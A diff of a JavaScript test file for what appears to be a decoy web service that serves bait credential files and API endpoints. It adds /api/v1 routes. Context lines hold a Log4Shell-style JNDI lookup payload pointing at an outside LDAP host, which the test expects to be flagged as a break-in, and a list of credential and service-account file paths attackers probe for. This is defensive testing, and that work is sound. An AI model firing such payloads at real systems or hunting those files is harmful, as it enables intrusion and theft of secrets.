@@ -33,7 +33,7 @@ function firm({ company = "firm.test", on = true, off = [], releases, parts = ["
 
 const ACCOUNTS = ["firebase-adminsdk", "serviceAccountKey", "service-account-key", "service_account", "service-account", "google-service-account", "gcp-service-account", "gcloud-service-key", "vertex"].map((name) => `/${name}.json`);
 const FILES = [...ACCOUNTS, "/config.js", "/api/config.js", "/.pypirc", "/git-credentials", "/.env.production.local"];
-const API = ["/api", "/api/", "/api/gql", "/graphql/api"];
+const API = ["/api", "/api/", "/api/v1", "/api/v1/", "/api/gql", "/graphql/api"];
 const QUERY = { query: "{ users { nodes { id name } } }" };
 
 test("they are there on every name of the company, and the same each time", async () => {
@@ -86,6 +86,7 @@ test("at /api only such a question is one", async () => {
   const attack = await ask("/api", { body: { query: "${jndi:ldap://198.51.100.1/a}" } });
   assert.deepEqual([attack.status, attack.action.includes("break-in")], [500, true]);
   assert.equal((await ask("/api")).text, (await ask("/", { host: "api.firm.test" })).text, "and without one it says what the API says of itself");
+  for (const path of ["/api/v1", "/api/v1/"]) assert.equal((await ask(path)).text, (await ask("/api")).text, "so does the address that the files name");
 });
 
 test("the settings script says what the others say, and its key opens the API", async () => {
